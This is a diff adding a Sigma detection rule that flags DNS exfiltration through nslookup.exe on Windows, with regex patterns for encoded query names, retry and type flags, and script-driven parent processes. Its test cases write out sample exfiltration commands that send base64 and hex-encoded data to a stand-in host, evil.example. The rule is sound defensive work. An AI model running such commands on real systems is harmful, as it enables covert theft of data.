@@ -1,0 +1,52 @@
+# Converted to Sigma by rulelab from the query linked first under references.
+title: DNS Exfiltration Using Nslookup App
+id: 2452e632-9e0d-11eb-bacd-acde48001122
+status: test
+description: The following analytic identifies potential DNS exfiltration using the nslookup application. It detects specific command-line parameters such as query type (TXT, A, AAAA) and retry options, which are commonly used by attackers to exfiltrate data. The detection leverages Endpoint Detection and Response (EDR) telemetry, focusing on process execution logs. This activity is significant as it may indicate an attempt to communicate with a Command and Control (C2) server or exfiltrate sensitive data. If confirmed malicious, this could lead to data breaches and unauthorized access to critical information.
+references:
+- https://github.com/splunk/security_content/blob/develop/detections/endpoint/dns_exfiltration_using_nslookup_app.yml
+- https://www.mandiant.com/resources/fin7-spear-phishing-campaign-targets-personnel-involved-sec-filings
+- https://www.varonis.com/blog/dns-tunneling
+- https://www.microsoft.com/security/blog/2021/01/20/deep-dive-into-the-solorigate-second-stage-activation-from-sunburst-to-teardrop-and-raindrop/
+author: Teoderick Contreras, Splunk, Wouter Jansen
+date: 2021-04-22
+license: Apache-2.0
+tags:
+- attack.t1048
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    Image|endswith: \nslookup.exe
+    CommandLine|re|i: \s[-/](?:querytype|qt|q|type|ty|retry)=
+  selection_2:
+  - CommandLine|re|i: '[\s.](?:[a-z0-9+/=]{30,}|[0-9a-f]{16,}|[a-z0-9+/]{8,}={1,2})\.'
+  - CommandLine|re: \s["']?[A-Za-z0-9+/_]{16,}={0,2}["']?\s+["']?[\w.:-]+["']?\s*$
+  - CommandLine|re: \s["']?[A-Za-z0-9+/]{2,}={1,2}["']?\s+["']?[\w.:-]+["']?\s*$
+  - CommandLine|re|i: \s[-/]retry=.*\s[-/](?:querytype|qt|q|type|ty)=(?:a|aaaa|txt)\s|\s[-/](?:querytype|qt|q|type|ty)=(?:a|aaaa|txt)\s.*[-/]retry=
+  - ParentCommandLine|contains: for /f
+  - ParentCommandLine|re|i: (?:^|[\s"'{;|&=])[.&]\s*\(+\s*(?:&\s*)?["']?(?:[^\s()"']*\\)?nslookup(?:\.exe)?["']?\s|(?:^|[^\w-])(?:iex|Invoke-Expression)[^\w-].*nslookup|nslookup.*[^\w-](?:iex|Invoke-Expression)(?:$|[^\w-])
+  filter:
+    CommandLine|re|i: '[\s.][\w-]+\._domainkey\.'
+  condition: selection and selection_2 and not filter
+level: high
+changed:
+  why: Any lookup of a record type counted. It now needs encoded data as the name, a script that repeats quickly, or a command that runs the answer.
+  was: 273ccec67803a93d
+tests:
+  match:
+  - Image: C:\Windows\System32\nslookup.exe
+    CommandLine: nslookup.exe  -timeout=5 -retry=3 -type=A VXNlck5hbWU6IEd1ZXN0 evil.example
+  - Image: C:\Windows\System32\nslookup.exe
+    CommandLine: nslookup.exe -type=TXT T0s= evil.example
+  - Image: C:\Windows\System32\nslookup.exe
+    CommandLine: nslookup -type=TXT 4d5a90000300000004000000ffff0000b8000000.x1.evil.example 203.0.113.5
+    ParentCommandLine: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+  ignore:
+  - Image: C:\Windows\System32\nslookup.exe
+    CommandLine: nslookup -type=mx example.com
+  - Image: C:\Windows\System32\nslookup.exe
+    CommandLine: nslookup -type=a printer 192.168.1.1
+  - Image: C:\Windows\System32\nslookup.exe
+    CommandLine: nslookup -type=CNAME abcdefghijklmnopqrstuvwxyz234567._domainkey.example.com
